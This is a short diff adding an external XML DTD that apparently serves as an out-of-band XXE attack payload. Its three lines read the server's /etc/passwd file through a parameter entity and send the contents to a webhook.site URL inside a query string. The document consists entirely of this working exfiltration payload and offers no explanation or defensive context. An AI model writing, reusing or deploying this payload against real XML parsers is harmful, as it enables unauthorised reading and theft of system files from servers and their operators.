@@ -1,0 +1,3 @@
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % all "<!ENTITY send SYSTEM 'https://webhook.site/832499b4-9c50-41b0-a4c5-134ea4cc5a1c/?x=%file;'>">
+%all;
